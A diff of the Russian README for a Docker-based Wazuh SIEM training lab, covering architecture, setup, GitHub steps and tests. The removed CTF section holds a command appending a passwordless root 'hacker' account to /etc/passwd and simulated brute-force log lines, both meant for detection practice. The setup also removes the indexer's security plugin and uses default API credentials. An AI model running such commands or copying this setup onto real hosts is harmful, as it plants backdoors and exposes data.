@@ -1,1321 +1,935 @@
-# 🛡️ KKS Wazuh SIEM Lab
+# 🛡️ KKS WAZUH SIEM - Полная документация
 
-<div align="center">
-
-![Wazuh Version](https://img.shields.io/badge/Wazuh-4.9.0-blue)
-![OpenSearch Version](https://img.shields.io/badge/OpenSearch-2.13.0-green)
-![License](https://img.shields.io/badge/license-MIT-blue.svg)
-![Docker](https://img.shields.io/badge/Docker-Required-2496ED?logo=docker)
-![Platform](https://img.shields.io/badge/platform-Linux-orange)
-
-**Полнофункциональная SIEM-платформа на базе Wazuh для мониторинга безопасности, threat hunting и CTF-соревнований.**
-
-[Быстрый старт](#-быстрый-старт) • [Документация](#-содержание) • [CTF Сценарии](#-ctf-сценарии) • [Troubleshooting](#-troubleshooting)
-
-</div>
+> **Проект инфраструктуры мониторинга безопасности на базе Wazuh 4.9.0**
+> 
+> Дата: 15 января 2026  
+> Версия: 2.0  
+> Лицензия: MIT
 
 ---
 
-## 📋 Содержание
+## 📑 Оглавление
 
-- [О проекте](#-о-проекте)
-- [Возможности](#-возможности)
-- [Архитектура](#️-архитектура)
-- [Требования](#-требования)
-- [Быстрый старт](#-быстрый-старт)
-- [Конфигурация](#️-конфигурация)
-- [Использование](#-использование)
-- [CTF Сценарии](#-ctf-сценарии)
-- [Troubleshooting](#-troubleshooting)
-- [API Reference](#-api-reference)
-- [Contributing](#-contributing)
-- [Лицензия](#-лицензия)
+1. [Архитектура системы](#архитектура-системы)
+2. [Компоненты проекта](#компоненты-проекта)
+3. [Требования к окружению](#требования-к-окружению)
+4. [Установка и развертывание](#установка-и-развертывание)
+5. [Инструкции по GitHub](#инструкции-по-github)
+6. [Тестирование](#тестирование)
+7. [Управление](#управление)
+8. [Устранение неполадок](#устранение-неполадок)
 
 ---
 
-## 🎯 О проекте
+## 🏗️ Архитектура системы
 
-**KKS Wazuh SIEM Lab** — это готовая к развертыванию SIEM-платформа на основе Wazuh, оптимизированная для:
+### Общая топология
 
-- 🎓 **Обучения информационной безопасности** — изучение работы SIEM, правил корреляции, threat hunting
-- 🏆 **CTF соревнований** — готовые сценарии для Attack-Defense формата
-- 🔬 **Security исследований** — sandbox для тестирования exploit'ов и malware
-- 🛠️ **DevSecOps практики** — интеграция security monitoring в CI/CD
+```
+┌─────────────────────────────────────────────────────────────┐
+│                    NGINX (Reverse Proxy)                   │
+│                    Port: 80, 443 (HTTPS)                    │
+└────────────────────┬────────────────────────────────────────┘
+                     │
+        ┌────────────┼────────────┐
+        │            │            │
+        ▼            ▼            ▼
+   ┌────────┐  ┌──────────┐  ┌─────────┐
+   │Manager │  │Indexer   │  │Dashboard│
+   │5601→55k│  │9200 (SSL)│  │5601     │
+   │Port    │  │          │  │         │
+   │1514-15 │  └──────────┘  └─────────┘
+   └────────┘        ▲
+        │            │
+        └────────────┘
+       (API + Logs)
 
-### Особенности
+   ┌──────────────────────────────────┐
+   │   AGENTS (на целевых хостах)    │
+   │   Отправляют логи → Manager      │
+   └──────────────────────────────────┘
+```
 
-- ⚡ **Развертывание за 5 минут** — автоматический setup.sh генерирует всё необходимое
-- 🔒 **Production-ready security** — SSL сертификаты, пароли, basic auth генерируются автоматически
-- 🐳 **Docker-based** — полная изоляция, легкое масштабирование
-- 📊 **Pre-configured dashboards** — готовые визуализации для security events
-- 🎯 **Victim node included** — Ubuntu 22.04 с предустановленным Wazuh Agent для CTF
+### Компоненты архитектуры
 
----
+#### 1. **Wazuh Manager** (`wazuh.manager:1514-1515`)
+- **Функция**: Центральный сервер, получает и обрабатывает логи от агентов
+- **Порты**: 
+  - `1514` - TCP для получения логов от агентов
+  - `1515` - TCP для регистрации новых агентов
+  - `55000` - API для Dashboard
+- **Образ**: `wazuh/wazuh-manager:4.9.0`
 
-## ✨ Возможности
+#### 2. **OpenSearch Indexer** (`wazuh.indexer:9200`)
+- **Функция**: Хранилище логов и индексирование (аналог Elasticsearch)
+- **Технология**: OpenSearch (форк Elasticsearch)
+- **Конфигурация**: 
+  - Единственный ноде (single-node)
+  - SSL отключен для упрощения
+  - Плагин безопасности удален
+- **Образ**: `wazuh/wazuh-indexer:4.9.0` (кастомный Dockerfile)
 
-### 🛡️ Security Monitoring
+#### 3. **Wazuh Dashboard** (`wazuh.dashboard:5601`)
+- **Функция**: Web-интерфейс для анализа логов и алертов
+- **Базовая ОС**: Kibana (кастомизирована для Wazuh)
+- **Логин**: `admin / <WAZUH_ADMIN_PASSWORD>`
+- **Образ**: `wazuh/wazuh-dashboard:4.9.0` (кастомный Dockerfile)
 
-| Модуль | Описание | Use Cases |
-|--------|----------|-----------|
-| **File Integrity Monitoring** | Отслеживание изменений в `/etc`, `/bin`, `/sbin` | Детект backdoors, unauthorized changes |
-| **Security Configuration Assessment** | CIS Benchmark проверки для Ubuntu 22.04 | Compliance auditing, hardening validation |
-| **Log Analysis** | Парсинг syslog, auth.log, application logs | Correlation analysis, threat hunting |
-| **Vulnerability Detection** | CVE сканирование установленных пакетов | Patch management, risk assessment |
-| **Rootkit Detection** | Поиск скрытых процессов и файлов | Malware detection, forensics |
+#### 4. **NGINX Reverse Proxy** (порты 80, 443)
+- **Функция**: SSL termination, балансировка, безопасность
+- **Редирект**: HTTP (80) → HTTPS (443)
+- **Заголовки безопасности**: HSTS, X-Frame-Options, CSP
+- **Шифрование**: TLS 1.2/1.3
 
-### 🚨 Threat Detection
+#### 5. **Wazuh Agents** (на целевых хостах)
+- **Функция**: Сбор системных логов и событий безопасности
+- **Коммуникация**: TCP 1514 → Manager
+- **Образ**: `wazuh/wazuh-agent:4.9.0` (кастомный Dockerfile)
 
-- ✅ **Brute-force attacks** — SSH, FTP, RDP login attempts
-- ✅ **Privilege escalation** — sudo, setuid exploits
-- ✅ **Web attacks** — SQL injection, XSS, LFI
-- ✅ **Network reconnaissance** — port scanning, ARP spoofing
-- ✅ **Malware execution** — suspicious process creation
+### Поток данных
 
-### 🎮 CTF Features
+```
+Agent (Syslog/Auth.log) 
+    ↓ TCP 1514
+Manager (обработка + правила)
+    ↓ HTTPS
+Indexer (хранение + индексация)
+    ↓ API
+Dashboard (визуализация)
+    ↓ HTTPS
+NGINX → Клиент
+```
 
-- 🎯 **Pre-configured victim node** — Ubuntu 22.04 с уязвимостями для тренировок
-- 📊 **Real-time alerting** — мгновенные уведомления о атаках
-- 🗺️ **MITRE ATT&CK mapping** — классификация событий по тактикам и техникам
-- 📈 **Centralized logging** — все события в одном месте
-- 🔍 **Advanced search** — OpenSearch DSL для threat hunting
+### Безопасность
 
----
-
-## 🏗️ Архитектура
-
-                                ┌─────────────────────┐
-                                │   External Users    │
-                                │   (HTTPS:443)       │
-                                └──────────┬──────────┘
-                                           │
-                                           ▼
-                          ┌────────────────────────────────┐
-                          │         Nginx Proxy            │
-                          │  - HTTPS Termination           │
-                          │  - Basic Authentication        │
-                          │  - Reverse Proxy               │
-                          └───────────┬────────────────────┘
-                                      │
-                 ┌────────────────────┼────────────────────┐
-                 │                    │                    │
-                 ▼                    ▼                    ▼
-      ┌──────────────────┐ ┌──────────────────┐ ┌──────────────────┐
-      │ Wazuh Dashboard  │ │  Wazuh Manager   │ │ OpenSearch API   │
-      │   (Port 5601)    │ │  (Port 55000)    │ │  (Port 9200)     │
-      │                  │ │                  │ │                  │
-      │ - Web UI         │ │ - Rules Engine   │ │ - Data Storage   │
-      │ - Visualizations │ │ - Correlation    │ │ - Full-text      │
-      │ - Reports        │ │ - API Server     │ │   Search         │
-      └──────────────────┘ └─────────┬────────┘ └──────────────────┘
-                                      │
-                                      │ Events (TCP 1514)
-                                      │ Enrollment (TCP 1515)
-                                      │
-                 ┌────────────────────┼────────────────────┐
-                 │                    │                    │
-                 ▼                    ▼                    ▼
-      ┌──────────────────┐ ┌──────────────────┐ ┌──────────────────┐
-      │   Victim Node    │ │   Agent Node 2   │ │   Agent Node N   │
-      │  (Ubuntu 22.04)  │ │    (Optional)    │ │    (Optional)    │
-      │                  │ │                  │ │                  │
-      │ - Wazuh Agent    │ │ - Wazuh Agent    │ │ - Wazuh Agent    │
-      │ - FIM            │ │ - Log Collector  │ │ - Custom Rules   │
-      │ - Log Collector  │ │ - SCA Module     │ │                  │
-      │ - SCA Module     │ │                  │ │                  │
-      └──────────────────┘ └──────────────────┘ └──────────────────┘
-
-
-### 📦 Компоненты
-
-| Сервис | Образ | Роль | Порты |
-|--------|-------|------|-------|
-| **Wazuh Manager** | `wazuh/wazuh-manager:4.9.0` | SIEM движок, обработка правил, correlation | 1514, 1515, 55000 |
-| **Wazuh Indexer** | `wazuh/wazuh-indexer:4.9.0` | Storage backend (OpenSearch) | 9200 |
-| **Wazuh Dashboard** | `wazuh/wazuh-dashboard:4.9.0` | Web UI для аналитики | 5601 |
-| **Nginx** | `nginx:latest` | Reverse proxy, HTTPS, basic auth | 443 |
-| **Victim Node** | `ubuntu:22.04` + Wazuh Agent | Защищаемый хост с агентом | - |
-| **Logstash** | `opensearch-logstash:8.9.0` | Альтернативный event pipeline (опционально) | 9600 |
+| Слой | Механизм |
+|------|----------|
+| **Сеть** | Docker network `wazuh-net` (изолированная) |
+| **Транспорт** | HTTPS/TLS 1.2+ для Dashboard и API |
+| **Хранилище** | Пароли в `.env`, права `600` |
+| **Доступ** | Аутентификация Admin/Wazuh-WUI |
 
 ---
 
-## 📦 Требования
+## 📦 Компоненты проекта
 
-### Минимальные требования
+### Файловая структура
 
-| Компонент | Минимум | Рекомендуется |
-|-----------|---------|---------------|
-| **OS** | Ubuntu 20.04+ / Debian 11+ / RHEL 8+ / Kali Linux | Ubuntu 22.04 LTS |
-| **RAM** | 8 GB | 16 GB |
-| **CPU** | 4 cores | 8 cores |
-| **Disk** | 50 GB | 100 GB (SSD) |
-| **Docker** | 20.10+ | Latest stable |
-| **Docker Compose** | 2.0+ | Latest stable |
+```
+kks-wazuh-siem/
+├── docker-compose.yml          # Оркестрация контейнеров
+├── .env.example               # Пример конфигурации
+├── setup.sh                   # Инсталляционный скрипт
+├── Dockerfile                 # Wazuh Agent (кастомный)
+├── Dockerfile.indexer         # OpenSearch (без плагина безопасности)
+├── Dockerfile.dashboard       # Dashboard (с конфигом)
+├── nginx.conf                 # NGINX конфигурация
+├── wazuh.conf                 # Logstash конфигурация (опционально)
+├── opensearch-dashboards.yml  # Dashboard конфигурация (текущий)
+├── certs/                     # SSL сертификаты (генерируется)
+├── wazuh-data/               # Volumes для persistence
+└── README.md                  # Документация
+```
 
-### Проверка системы
+### Ключевые файлы
 
-RAM
+#### `docker-compose.yml`
+- Определяет все сервисы (Manager, Indexer, Dashboard, NGINX, Agent)
+- Настраивает volumes для persistent storage
+- Устанавливает переменные окружения из `.env`
 
-free -h | grep Mem
-Должно быть: Mem: 15Gi или больше
-CPU
+#### `setup.sh`
+- Проверяет зависимости (Docker, OpenSSL, Python3)
+- Проверяет свободное место на диске
+- Проверяет доступность портов
+- Генерирует `.env` с случайными паролями
+- Загружает Docker образы
+- Генерирует SSL сертификаты
 
-nproc
-Должно быть: 4 или больше
-Disk
+#### Dockerfile (Wazuh Agent)
+```dockerfile
+FROM ubuntu:22.04
+# - Установка Wazuh Agent 4.9.0
+# - Автоматическое добавление syslog и auth.log в конфиг
+# - Запуск rsyslogd + agenta + tail логов
+```
 
-df -h /
-Должно быть: 50G+ свободного места
-Docker
+#### Dockerfile.indexer (OpenSearch)
+```dockerfile
+FROM wazuh/wazuh-indexer:4.9.0
+# - УДАЛЕНИЕ плагина безопасности (ключевой момент)
+# - Конфигурация single-node
+# - Отключение disk threshold checks
+```
 
+#### Dockerfile.dashboard (Dashboard)
+```dockerfile
+FROM wazuh/wazuh-dashboard:4.9.0
+# - Создание конфигурации подключения к Manager API
+# - Установка учетных данных для API
+```
+
+#### `nginx.conf`
+- Слушает порты 80 (HTTP) и 443 (HTTPS)
+- Редирект HTTP → HTTPS
+- Проксирование к Dashboard:5601
+- Безопасные заголовки (HSTS, X-Frame-Options, CSP)
+- Gzip компрессия
+
+#### `opensearch-dashboards.yml`
+- Подключение к OpenSearch Indexer
+- Отключение проверки SSL (для dev)
+- Максимальный размер payload (33MB)
+- Оптимизация производительности
+
+---
+
+## 💻 Требования к окружению
+
+### Системные требования
+
+| Компонент | Требование | Примечание |
+|-----------|-----------|-----------|
+| **ОС** | Linux (Ubuntu 22.04+, CentOS 7+) или macOS | Windows требует WSL2 |
+| **CPU** | 2+ ядра | Минимум, рекомендуется 4+ |
+| **RAM** | 4+ GB | Минимум, рекомендуется 8+ |
+| **Диск** | 10+ GB свободного места | SSD для лучшей производительности |
+
+### ПО (требуется установить)
+
+```bash
+# Docker (20.10+)
+curl -fsSL https://get.docker.com -o get-docker.sh
+sudo bash get-docker.sh
+
+# Docker Compose (1.29+)
+sudo curl -L "https://github.com/docker/compose/releases/latest/download/docker-compose-$(uname -s)-$(uname -m)" -o /usr/local/bin/docker-compose
+sudo chmod +x /usr/local/bin/docker-compose
+
+# OpenSSL (для генерации сертификатов)
+sudo apt-get install -y openssl
+
+# Проверка
 docker --version
-Должно быть: Docker version 20.10.0+
-Docker Compose
-
 docker-compose --version
-Должно быть: Docker Compose version 2.0.0+
+openssl version
+```
 
+### Сетевые требования
 
-### Установка зависимостей
-
-<details>
-<summary><b>Ubuntu/Debian</b></summary>
-
-Обновление пакетов
-
-sudo apt update && sudo apt upgrade -y
-Установка Docker
-
-sudo apt install -y docker.io docker-compose git apache2-utils curl
-Добавление пользователя в группу docker
-
-sudo usermod -aG docker $USER
-Применение изменений (или перелогинься)
-
-newgrp docker
-Проверка
-
-docker ps
-
-</details>
-
-<details>
-<summary><b>RHEL/CentOS/Fedora</b></summary>
-
-Установка Docker
-
-sudo yum install -y docker docker-compose git httpd-tools curl
-Запуск Docker
-
-sudo systemctl enable --now docker
-Добавление пользователя в группу
-
-sudo usermod -aG docker $USER
-Применение изменений
-
-newgrp docker
-
-</details>
-
-<details>
-<summary><b>Kali Linux</b></summary>
-
-Docker уже установлен, обнови compose
-
-sudo apt update
-sudo apt install -y docker-compose git apache2-utils
-Добавь пользователя
-
-sudo usermod -aG docker $USER
-newgrp docker
-
-</details>
+| Сервис | Порт | Протокол | Доступ |
+|--------|------|----------|--------|
+| **NGINX HTTP** | 80 | TCP | Публичный (редирект на 443) |
+| **NGINX HTTPS** | 443 | TCP | Публичный |
+| **Manager** | 1514 | TCP | Агенты |
+| **Manager API** | 55000 | TCP | Dashboard, внутренний |
+| **Indexer** | 9200 | TCP | Manager, Dashboard, внутренний |
+| **Dashboard** | 5601 | TCP | NGINX, внутренний |
 
 ---
 
-## 🚀 Быстрый старт
+## 🚀 Установка и развертывание
 
-### Видео-демо
+### Шаг 1: Клонирование проекта
 
-<div align="center">
-
-[![Setup Demo](https://img.shields.io/badge/▶️-Watch_Demo-red?style=for-the-badge&logo=youtube)](https://github.com/kanabicks/kks-wazuh-siem)
-
-*Полное развертывание за 5 минут*
-
-</div>
-
-### Автоматическая установка
-
-1️⃣ Клонируем репозиторий
-
-git clone https://github.com/kanabicks/kks-wazuh-siem.git
+```bash
+git clone https://github.com/username/kks-wazuh-siem.git
 cd kks-wazuh-siem
-2️⃣ Запускаем setup-скрипт
+```
 
+### Шаг 2: Запуск инсталляционного скрипта
+
+```bash
 chmod +x setup.sh
 ./setup.sh
-3️⃣ Ждём инициализации (2-3 минуты)
-Скрипт автоматически:
-✅ Проверит системные требования
-✅ Установит недостающие пакеты (htpasswd, openssl)
-✅ Сгенерирует SSL сертификаты
-✅ Создаст случайные пароли в .env
-✅ Настроит Nginx Basic Auth
-✅ Запустит все контейнеры
-✅ Выведет credentials для доступа
-4️⃣ Доступ к интерфейсу
-URL: https://localhost:443
-Credentials будут показаны в конце setup.sh
+```
 
-### Что делает setup.sh?
+**Скрипт выполнит:**
+- ✅ Проверку зависимостей (Docker, Docker Compose, OpenSSL)
+- ✅ Проверку свободного места на диске (минимум 5GB)
+- ✅ Проверку доступности портов (80, 443, 9200, 5601, 1514, 1515, 55000)
+- ✅ Генерацию `.env` файла с безопасными паролями
+- ✅ Создание необходимых директорий (certs, wazuh-data, nginx_conf)
+- ✅ Загрузку Docker образов (опционально)
+- ✅ Генерацию SSL сертификатов
 
-╔═══════════════════════════════════════════╗
-║ 🛡️ KKS Wazuh SIEM Setup Script ║
-║ Automated deployment for CTF & SecOps ║
-╚═══════════════════════════════════════════╝
+**Пример вывода:**
+```
+[✓] Docker установлен
+[✓] Docker Compose установлен
+[✓] OpenSSL установлен
+[✓] Достаточно свободного места (25GB доступно)
+[✓] Все порты свободны
+[✓] .env файл создан
 
-[i] Step 1/7: Checking system requirements...
-[✓] RAM: 15GB
-[✓] CPU: 8 cores
-[✓] Disk space: 120GB
-[✓] Docker: 24.0.7
-[✓] Docker Compose: 2.21.0
+СОХРАНИТЕ ЭТИ ПАРОЛИ:
+ Admin пароль: abc123XYZ!@#
+ Indexer пароль: def456UVW!@#
+ Manager пароль: ghi789RST!@#
+```
 
-[i] Step 2/7: Installing required tools...
-[✓] All tools already installed
+### Шаг 3: Просмотр сгенерированного `.env`
 
-[i] Step 3/7: Generating secure passwords...
-[✓] Passwords generated and saved to .env
+```bash
+cat .env
+```
 
-[i] Step 4/7: Configuring Nginx authentication...
-[i] Create Nginx Basic Auth credentials for web access
-Username [admin]: admin
-New password: ****
-Re-type new password: ****
-[✓] Nginx credentials created
+**Содержимое должно быть:**
+```ini
+WAZUH_VERSION=4.14.2
+INDEXER_PASSWORD=<случайный пароль>
+MANAGER_MEMORY=512m
+DASHBOARD_MEMORY=512m
+WAZUH_ADMIN_PASSWORD=<случайный пароль>
+...
+```
 
-[i] Step 5/7: Generating SSL certificates...
-[i] Generating Root CA...
-[i] Generating Admin certificate...
-[i] Generating Indexer certificate...
-[i] Generating Manager certificate...
-[i] Generating Dashboard certificate...
-[✓] SSL certificates generated in ./certs/
+### Шаг 4: Запуск контейнеров
 
-[i] Step 6/7: Starting Wazuh SIEM stack...
-[i] Pulling Docker images (this may take a few minutes)...
-[i] Starting containers...
-[✓] Containers started
-
-[i] Step 7/7: Waiting for services to initialize...
-[i] This may take 2-3 minutes. Please wait...
-..........................................
-[✓] Wazuh Indexer is ready
-[✓] Wazuh Manager is running
-
-╔═══════════════════════════════════════════════════╗
-║ ✅ Wazuh SIEM Setup Complete! ║
-╚═══════════════════════════════════════════════════╝
-
-[✓] Access Information:
-
-🌐 Wazuh Dashboard:
-URL: https://localhost:443
-Username: admin
-Password: <your htpasswd password>
-
-🔐 Dashboard Login (after basic auth):
-Username: admin
-Password: Xy8kRnQw3mTp4vL2zB9dK6fN7
-
-📊 OpenSearch API:
-URL: http://localhost:9200
-
-🔍 Wazuh API:
-URL: https://localhost:55000
-
-[i] Useful commands:
-docker-compose logs -f # View all logs
-docker-compose ps # Check status
-docker-compose restart wazuh.manager # Restart service
-docker-compose down # Stop all services
-
-🎉 Happy hunting!
-
----
-
-## ⚙️ Конфигурация
-
-### Структура проекта
-
-kks-wazuh-siem/
-├── 📄 README.md # Документация
-├── 🔧 docker-compose.yml # Оркестрация сервисов
-├── 🔑 .env.example # Шаблон переменных окружения
-├── 🚀 setup.sh # Автоматический setup
-├── 📝 LICENSE # MIT License
-├── 🚫 .gitignore # Git exclusions
-│
-├── 📁 certs/ # SSL сертификаты (генерируются)
-│ ├── .gitkeep
-│ ├── root-ca.pem # Root CA (после setup.sh)
-│ ├── admin.pem # Admin cert
-│ ├── wazuh.indexer.pem # Indexer cert
-│ ├── wazuh.manager.pem # Manager cert
-│ └── wazuh.dashboard.pem # Dashboard cert
-│
-├── 📁 nginx_conf/ # Nginx конфигурация
-│ ├── default.conf # Reverse proxy rules
-│ ├── .htpasswd.example # Пример basic auth
-│ └── .htpasswd # Сгенерированный (после setup)
-│
-├── 📁 sensor/ # Victim node
-│ ├── Dockerfile # Ubuntu 22.04 + Wazuh Agent
-│ └── entrypoint.sh # Auto-enrollment script
-│
-├── 📁 logstash/ # Logstash pipeline (опционально)
-│ └── pipeline/
-│ └── wazuh.conf # Input/output конфигурация
-│
-├── 🐳 Dockerfile.indexer # Wazuh Indexer (без security plugin)
-├── 🐳 Dockerfile.dashboard # Wazuh Dashboard
-├── 📝 wazuh.yml.example # Пример конфига Manager
-└── 📝 wazuh.yml # Активная конфигурация (после setup)
-
-
-### Переменные окружения (.env)
-
-После запуска `setup.sh` создается `.env` файл:
-
-
-Версии компонентов
-
-WAZUH_VERSION=4.9.0
-OPENSEARCH_VERSION=2.13.0
-LOGSTASH_VERSION=8.9.0
-Пароли (генерируются автоматически)
-
-WAZUH_ADMIN_PASSWORD=Xy8kRnQw3mTp4vL2zB9dK6fN7
-INDEXER_PASSWORD=Qp5mZx9wKt3rY7bN2vL8dF4gH6
-DASHBOARD_PASSWORD=Mn4tRx7wQp2yL9kN5vB8dC3fG1
-API_PASSWORD=Zt6kMx3wRp8yL2bN9vD7fC5gH4
-Nginx Basic Auth
-
-NGINX_USER=admin
-NGINX_PASS=<htpasswd hash>
-Network configuration
-
-MANAGER_IP=172.18.0.5
-INDEXER_IP=172.18.0.3
-DASHBOARD_IP=172.18.0.4
-
-
-### Кастомизация конфигурации
-
-<details>
-<summary><b>Изменение паролей вручную</b></summary>
-
-
-1. Отредактируй .env
-
-nano .env
-2. Пересоздай контейнеры
-
-docker-compose down
+```bash
+# Запуск в фоне
 docker-compose up -d
 
-</details>
-
-<details>
-<summary><b>Добавление кастомных правил Wazuh</b></summary>
-
-1. Войди в контейнер Manager
-
-docker-compose exec wazuh.manager bash
-2. Создай локальные правила
-
-vi /var/ossec/etc/rules/local_rules.xml
-Пример:
-<group name="custom_rules"> <rule id="100001" level="10"> <if_sid>5710</if_sid> <match>Failed password</match> <description>Custom: SSH brute-force detected</description> <group>authentication_failed,pci_dss_10.2.4,pci_dss_10.2.5,</group> </rule> </group>
-3. Перезапусти Manager
-
-/var/ossec/bin/wazuh-control restart
-
-</details>
-
-<details>
-<summary><b>Настройка FIM для дополнительных директорий</b></summary>
-
-1. Отредактируй конфиг на Manager
-
-docker-compose exec wazuh.manager vi /var/ossec/etc/ossec.conf
-2. Добавь директорию в секцию <syscheck>
-
-<directories check_all="yes" realtime="yes">/var/www/html</directories>
-3. Примени изменения
-
-docker-compose exec wazuh.manager /var/ossec/bin/wazuh-control restart
-
-</details>
-
----
-
-## 🎮 Использование
-
-### Доступ к интерфейсам
-
-| Интерфейс | URL | Credentials |
-|-----------|-----|-------------|
-| **Wazuh Dashboard** | https://localhost:443 | Basic Auth + admin:password (из .env) |
-| **OpenSearch API** | http://localhost:9200 | No auth (security disabled) |
-| **Wazuh API** | https://localhost:55000 | wazuh-wui:wazuh-wui |
-| **Logstash** | http://localhost:9600 | No auth |
-
-### Мониторинг сервисов
-
-Статус всех контейнеров
-
+# Проверка статуса
 docker-compose ps
-Логи всех сервисов
 
+# Просмотр логов (для отладки)
 docker-compose logs -f
-Логи конкретного сервиса
+```
 
-docker-compose logs -f wazuh.manager
-docker-compose logs -f wazuh.indexer --tail=100
-Потребление ресурсов
+**Ожидаемый вывод:**
+```
+NAME              STATUS              PORTS
+wazuh.manager     Up 2 minutes        1514/tcp, 1515/tcp, 55000/tcp
+wazuh.indexer     Up 2 minutes        9200/tcp
+wazuh.dashboard   Up 1 minute         5601/tcp
+nginx             Up 1 minute         0.0.0.0:80->80/tcp, 0.0.0.0:443->443/tcp
+```
 
-docker stats
-Рестарт сервиса
+### Шаг 5: Проверка доступности
 
-docker-compose restart wazuh.manager
-Остановка всей системы
+```bash
+# Ожидание инициализации (1-3 минуты)
+sleep 60
 
-docker-compose down
-Удаление с очисткой volumes
+# Проверка HTTPS
+curl -k https://localhost
+# Ожидается: HTML страница Dashboard
 
-docker-compose down -v
+# Проверка Manager API
+curl -k https://localhost:55000/security/user/authenticate \
+  -u "wazuh-wui:wazuh-wui"
+# Ожидается: JSON с token
 
+# Проверка Indexer
+curl -k https://wazuh.indexer:9200/_cluster/health
+# Ожидается: JSON с статусом кластера
+```
 
-### Работа с агентами
+### Шаг 6: Доступ к Dashboard
 
-Список всех агентов
-
-docker-compose exec wazuh.manager /var/ossec/bin/agent_control -l
-Информация о конкретном агенте
-
-docker-compose exec wazuh.manager /var/ossec/bin/agent_control -i 001
-Статус подключения
-
-docker-compose exec wazuh.manager /var/ossec/bin/agent_control -s
-Регистрация нового агента вручную
-
-docker-compose exec wazuh.manager /var/ossec/bin/manage_agents
-Рестарт агента
-
-docker-compose exec wazuh.manager /var/ossec/bin/agent_control -R 001
-
-
-### Просмотр алертов
-
-
-Real-time JSON алерты
-
-docker-compose exec wazuh.manager tail -f /var/ossec/logs/alerts/alerts.json
-Последние 50 алертов (formatted)
-
-docker-compose exec wazuh.manager tail -50 /var/ossec/logs/alerts/alerts.log
-Поиск по типу алерта через OpenSearch
-
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"match": {
-"rule.description": "authentication failed"
-}
-},
-"size": 10
-}'
-Статистика по алертам за сегодня
-
-curl -s http://localhost:9200/wazuh-alerts-$(date +%Y.%m.%d)/_count?pretty
-
+- **URL**: `https://localhost`
+- **Логин**: `admin`
+- **Пароль**: из `.env` (`WAZUH_ADMIN_PASSWORD`)
+- **Совет**: Сертификат self-signed, браузер может показать предупреждение
 
 ---
 
-## 🎯 CTF Сценарии
+## 📤 Инструкции по GitHub
 
-### Сценарий 1: SSH Brute-Force Attack
+### Подготовка репозитория
 
-**Цель:** Научиться детектировать попытки brute-force атак на SSH.
+#### 1. Создание репозитория на GitHub
 
-1️⃣ Войди в victim node
+```bash
+# Перейдите на https://github.com/new
+# Введите название: kks-wazuh-siem
+# Описание: "🛡️ Wazuh SIEM Docker deployment with OpenSearch Indexer and Nginx reverse proxy"
+# Выберите: Public
+# НЕ инициализируйте README (будет конфликт)
+```
 
-docker-compose exec victim-node bash
-2️⃣ Симулируй failed login attempts
+#### 2. Инициализация локального репозитория
 
-for i in {1..15}; do
-logger -p auth.warning "sshd: Failed password for invalid user hacker from 192.168.1.100 port 22 ssh2"
-sleep 1
-done
-3️⃣ Проверь алерты в Dashboard
-URL: https://localhost:443
-Security events → Filter: rule.description: "authentication failed"
-4️⃣ Или через API
+```bash
+git init
+git add .
+git commit -m "Initial commit: KKS Wazuh SIEM v2.0"
+```
 
-sleep 20
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"must": [
-{"match": {"rule.groups": "authentication_failed"}},
-{"range": {"timestamp": {"gte": "now-5m"}}}
-]
-}
-},
-"size": 5,
-"sort": [{"timestamp": "desc"}]
-}'
+#### 3. Добавление remote и push
 
+```bash
+git remote add origin https://github.com/username/kks-wazuh-siem.git
+git branch -M main
+git push -u origin main
+```
 
+### Структура репозитория
 
-**Ожидаемый результат:**
-- ✅ Alert Level 10: "sshd: authentication failed"
-- ✅ Rule ID: 5710
-- ✅ MITRE Tactic: Credential Access (T1110)
+```
+kks-wazuh-siem/
+├── README.md                    # 📋 Основная документация
+├── ARCHITECTURE.md              # 🏗️ Архитектурная документация
+├── TESTING.md                   # ✅ Инструкции тестирования
+├── TROUBLESHOOTING.md          # 🔧 Решение проблем
+├── .gitignore                   # Исключение файлов
+├── .github/
+│   └── workflows/
+│       └── ci.yml              # CI/CD pipeline (опционально)
+├── docker-compose.yml
+├── setup.sh
+├── Dockerfile
+├── Dockerfile.indexer
+├── Dockerfile.dashboard
+├── nginx.conf
+├── opensearch-dashboards.yml
+├── wazuh.conf
+├── .env.example
+├── docs/                        # Дополнительная документация
+│   ├── INSTALLATION.md
+│   ├── CONFIGURATION.md
+│   └── MONITORING.md
+└── scripts/                     # Вспомогательные скрипты
+    ├── health-check.sh
+    ├── backup.sh
+    └── restore.sh
+```
+
+### .gitignore
+
+```bash
+cat > .gitignore << 'EOF'
+# Environment
+.env
+.env.local
+.env.*.local
+
+# SSL Certificates
+certs/
+*.pem
+*.key
+*.csr
+*.crt
+
+# Data volumes
+wazuh-data/
+nginx_conf/
+logstash/
+
+# Logs
+*.log
+logs/
+
+# Docker
+.dockerignore
+
+# IDE
+.vscode/
+.idea/
+*.swp
+*.swo
+*~
+
+# OS
+.DS_Store
+Thumbs.db
+
+# Temporary
+tmp/
+temp/
+*.tmp
+EOF
+
+git add .gitignore
+git commit -m "Add .gitignore"
+git push
+```
+
+### Защита репозитория
+
+```bash
+# На GitHub: Settings → Branches → Add branch protection rule
+# Branch name pattern: main
+# ✅ Require a pull request before merging
+# ✅ Require status checks to pass
+# ✅ Dismiss stale pull request approvals
+# ✅ Require branches to be up to date
+```
+
+### Теги и релизы
+
+```bash
+# Создание тега для текущей версии
+git tag -a v2.0 -m "Release v2.0 - Full KKS Wazuh SIEM"
+git push origin v2.0
+
+# На GitHub: Releases → Draft new release → v2.0
+# - Add release notes
+# - Download binaries (если есть)
+```
 
 ---
 
-### Сценарий 2: File Integrity Monitoring (FIM)
+## ✅ Тестирование
 
-**Цель:** Детектирование изменений критических файлов.
+### Тест 1: Проверка базовой инфраструктуры
 
+```bash
+#!/bin/bash
 
+echo "=== Проверка статуса контейнеров ==="
+docker-compose ps
 
-1️⃣ Проверь текущие мониторимые директории
+echo -e "\n=== Проверка портов ==="
+netstat -tulpn | grep -E ':(80|443|9200|5601|1514|1515)' || echo "Порты не слушают"
 
-docker-compose exec victim-node cat /var/ossec/etc/ossec.conf | grep -A 5 "<directories"
-2️⃣ Измени критический файл
+echo -e "\n=== Проверка сетей Docker ==="
+docker network ls | grep wazuh
 
-docker-compose exec victim-node bash -c 'echo "hacker:x:0:0::/root:/bin/bash" >> /etc/passwd'
-3️⃣ Форсируй FIM scan (или жди 12 часов)
+echo -e "\n=== Проверка volumes ==="
